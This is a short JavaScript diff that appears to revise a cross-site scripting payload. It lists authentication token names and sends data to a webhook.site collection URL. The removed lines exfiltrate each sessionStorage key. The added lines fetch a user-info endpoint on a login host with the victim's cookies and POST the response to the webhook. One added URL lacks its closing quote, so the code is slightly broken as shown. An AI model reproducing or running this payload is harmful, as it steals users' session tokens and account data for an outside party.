@@ -9,15 +9,17 @@
 
         const tokenNames = ['JWT', 'token', 'access_token', 'auth_token', 'JWT_token'];
 
-        for (let i = 0; i < sessionStorage.length; i++) {
-            const key = sessionStorage.key(i);
-
-            fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
+        fetch('https://login.sketchycompany.upd-dcs.work/userinfo, {
+          credentials: 'include' 
+        })
+        .then(r => r.text())
+        .then(data => {
+          fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
                 method: 'POST',
-                body: key,
+                body: data,
                 credentials: "include"
             });
-        }
+        });
 
         fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
                 method: 'POST',
